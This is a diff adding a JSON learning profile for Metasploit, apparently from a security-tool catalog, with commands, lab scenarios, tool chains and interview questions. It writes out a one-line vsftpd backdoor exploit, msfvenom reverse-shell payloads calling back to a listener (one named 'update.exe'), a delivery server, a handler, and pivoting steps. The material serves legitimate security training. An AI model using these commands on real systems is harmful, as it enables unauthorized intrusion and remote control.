@@ -1,0 +1,120 @@
+{
+  "name": "Metasploit",
+  "category": "Network, Traffic & Exploitation",
+  "aliases": ["Metasploit Framework"],
+  "tagline": "A modular exploitation framework that bundles exploits, payloads and auxiliary modules into one console, used to develop and run authorized exploitation and post-exploitation workflows.",
+  "levels": {
+    "basic": {
+      "goal": "Launch the console, find a module and run it against a lab target.",
+      "concepts": [
+        "Modules are grouped into exploits, auxiliary, post, payloads, encoders and nops",
+        "A workflow is search, use, show options, set options, then run or exploit",
+        "Payloads are chosen separately from the exploit module and must match the target architecture"
+      ],
+      "commands": [
+        {"cmd": "msfconsole", "note": "Start the interactive Metasploit console."},
+        {"cmd": "search type:exploit name:vsftpd", "note": "Search for exploit modules matching a product name, run inside msfconsole."},
+        {"cmd": "use exploit/unix/ftp/vsftpd_234_backdoor", "note": "Select a module to configure and run, inside msfconsole."}
+      ]
+    },
+    "intermediate": {
+      "goal": "Configure modules fully and manage sessions from successful exploitation.",
+      "concepts": [
+        "show options lists required fields such as RHOSTS, RPORT and LHOST that must be set before running",
+        "Meterpreter is an advanced payload with its own command set for post-exploitation on a compromised lab host",
+        "Sessions can be backgrounded and listed, then interacted with again later"
+      ],
+      "commands": [
+        {"cmd": "set RHOSTS 10.10.10.10", "note": "Set the target host for the selected module, inside msfconsole."},
+        {"cmd": "set payload linux/x64/meterpreter/reverse_tcp", "note": "Choose a payload compatible with the target, inside msfconsole."},
+        {"cmd": "sessions -l", "note": "List active sessions from successful exploitation, inside msfconsole."}
+      ]
+    },
+    "advanced": {
+      "goal": "Automate module use, handle payloads independently and pivot through compromised hosts.",
+      "concepts": [
+        "Resource scripts automate a sequence of console commands for repeatable lab setups",
+        "msfvenom generates standalone payloads for cases where no built-in exploit delivers them",
+        "Routing through a session lets you reach a second lab network segment"
+      ],
+      "commands": [
+        {"cmd": "msfconsole -q -r setup.rc", "note": "Run Metasploit quietly and execute a resource script of console commands."},
+        {"cmd": "msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=10.10.10.1 LPORT=4444 -f elf -o shell.elf", "note": "Generate a standalone Meterpreter payload for a Linux lab target."},
+        {"cmd": "use post/multi/manage/autoroute", "note": "Pivot traffic through an existing session to reach another segment, inside msfconsole."}
+      ]
+    },
+    "expert": {
+      "goal": "Extend the framework and understand where it does and does not fit.",
+      "concepts": [
+        "Modules are Ruby classes following a documented API, and custom modules can be written and loaded",
+        "Database integration (msfdb) stores hosts, services and loot for larger engagements",
+        "Signature-based defenses often detect default payloads, so encoding alone is not a reliable bypass and real evasion needs custom payload development beyond the framework's documented scope"
+      ],
+      "commands": [
+        {"cmd": "msfdb init && msfconsole", "note": "Initialize the Metasploit database and start the console with database features enabled."},
+        {"cmd": "db_import scan.xml", "note": "Import Nmap XML results into the Metasploit database, inside msfconsole."}
+      ]
+    }
+  },
+  "scenarios": [
+    {
+      "title": "Exploit a known backdoor in a lab VM",
+      "context": "You are working through a vulnerable-by-design VM that runs an outdated FTP server with a documented backdoor. You have full authorization to attack this isolated lab machine.",
+      "approach": [
+        "Scan the host and confirm the FTP version with Nmap",
+        "Search Metasploit for a matching exploit module",
+        "Set RHOSTS and verify options with show options",
+        "Run the exploit and confirm you receive a session",
+        "Document the module name and options used for your report"
+      ],
+      "outcome": "You gain a shell on the lab VM and record the exact steps for reproducibility."
+    },
+    {
+      "title": "Post-exploitation enumeration on a compromised lab host",
+      "context": "After gaining a Meterpreter session on an authorized lab target, you need to understand the host before deciding next steps.",
+      "approach": [
+        "Background the session and confirm it in the sessions list",
+        "Interact with the session and run sysinfo and getuid",
+        "Run a post module to enumerate users or installed software",
+        "Use autoroute if a second subnet is visible from this host",
+        "Record findings and avoid making persistent changes without authorization"
+      ],
+      "outcome": "You build an accurate picture of the host and network without leaving unauthorized changes."
+    }
+  ],
+  "chains": [
+    {
+      "title": "From scan to verified exploit",
+      "steps": [
+        {"tool": "Nmap", "cmd": "nmap -sV -oX scan.xml 10.10.10.10", "why": "Identifies the exact service version Metasploit modules need to match."},
+        {"tool": "Searchsploit", "cmd": "searchsploit --nmap scan.xml", "why": "Confirms whether a public exploit exists before searching Metasploit specifically."},
+        {"tool": "Metasploit", "cmd": "msfconsole -q -x 'search vsftpd; use exploit/unix/ftp/vsftpd_234_backdoor; set RHOSTS 10.10.10.10; run'", "why": "Runs the matched module directly against the confirmed target."}
+      ]
+    },
+    {
+      "title": "Generate, deliver and catch a custom payload",
+      "steps": [
+        {"tool": "Msfvenom", "cmd": "msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.10.1 LPORT=4444 -f exe -o update.exe", "why": "Builds a standalone payload for a lab Windows target where no direct exploit module applies."},
+        {"tool": "Python", "cmd": "python3 -m http.server 8000", "why": "Serves the payload file so it can be downloaded by the lab target."},
+        {"tool": "Metasploit", "cmd": "msfconsole -q -x 'use exploit/multi/handler; set payload windows/x64/meterpreter/reverse_tcp; set LHOST 10.10.10.1; set LPORT 4444; run'", "why": "Starts a listener to catch the connection once the payload executes on the lab target."}
+      ]
+    }
+  ],
+  "alternatives": [
+    {"name": "Cobalt Strike", "useWhen": "You need a commercial red team platform with advanced command and control for a formal engagement."},
+    {"name": "Sliver", "useWhen": "You want an open source, cross-platform command and control framework as an alternative to Meterpreter."},
+    {"name": "Manual exploitation with Python or a custom script", "useWhen": "You need precise control over an exploit that the framework does not already model well."},
+    {"name": "Empire or Covenant", "useWhen": "The engagement focuses on post-exploitation in Windows Active Directory environments."}
+  ],
+  "pitfalls": [
+    "Only run exploits and payloads against systems you own or are explicitly authorized to test, since unauthorized access is illegal.",
+    "Default payload signatures are often flagged by antivirus and EDR, so treat raw msfvenom output as a lab or training aid, not an evasion technique.",
+    "Leaving an exploit or listener running, or forgetting to clean up sessions and dropped files, can disrupt a shared lab environment."
+  ],
+  "interviewQs": [
+    {"q": "What is the difference between an exploit module and an auxiliary module in Metasploit?", "a": "An exploit module delivers a payload by taking advantage of a vulnerability to gain code execution. An auxiliary module performs actions like scanning, fuzzing or authentication testing without necessarily gaining a session."},
+    {"q": "What is Meterpreter and why is it useful?", "a": "It is an advanced, in-memory payload that gives a rich command set for post-exploitation, such as file transfer, process migration and pivoting. It communicates over an encrypted channel with the framework."},
+    {"q": "How would you pivot to a network segment only reachable from a compromised host?", "a": "Use a post module like autoroute on the existing session to add a route through it, then point other modules or proxychains at the new subnet through that session."},
+    {"q": "Why might a Metasploit payload fail against a modern endpoint protection product?", "a": "Default payloads and encoders are well known to security vendors and are often signature or behavior detected. Bypassing modern defenses usually needs custom payload development outside the framework's default output."}
+  ]
+}
